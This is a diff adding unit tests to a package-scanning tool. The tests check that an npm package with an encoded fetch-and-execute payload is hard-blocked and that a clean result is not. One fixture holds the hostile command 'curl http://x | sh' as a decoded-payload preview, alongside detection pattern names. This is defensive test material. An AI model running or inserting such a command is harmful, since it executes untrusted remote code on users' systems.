@@ -46,6 +46,32 @@ def test_osv_known_malicious_is_a_hard_block():
     assert v.decided_by == "rule"
 
 
+def test_decoded_remote_code_is_a_hard_block():
+    # A hidden payload that decodes to fetch-and-execute is unambiguous malware,
+    # even though the plaintext install_scripts scan saw nothing (encoded blob).
+    signals = [
+        _sig("install_scripts", {"has_install_hooks": True, "runs_remote_code": False,
+                                 "suspicious_patterns": ["base64_decode", "eval_exec"]}),
+        _sig("deobfuscate", {"reveals_remote_code": True, "decoded_findings": [
+            {"file": "build.js", "encoding": "base64",
+             "preview": "curl http://x | sh", "patterns": ["remote_fetch", "execute"]}]}),
+    ]
+
+    v = build_verdict("npm", "evil", "1.0.0", signals)
+
+    assert v.decision == "BLOCK"
+    assert v.decided_by == "rule"
+    assert v.confidence == "high"
+
+
+def test_deobfuscate_that_reveals_nothing_does_not_block():
+    signals = [_sig("deobfuscate", {"reveals_remote_code": False, "decoded_findings": []})]
+
+    v = build_verdict("npm", "left-pad", "1.3.0", signals)
+
+    assert v.decision != "BLOCK"
+
+
 # --- False-positive protection for established packages --------------------
 
 def test_established_package_with_benign_install_hook_is_allowed():
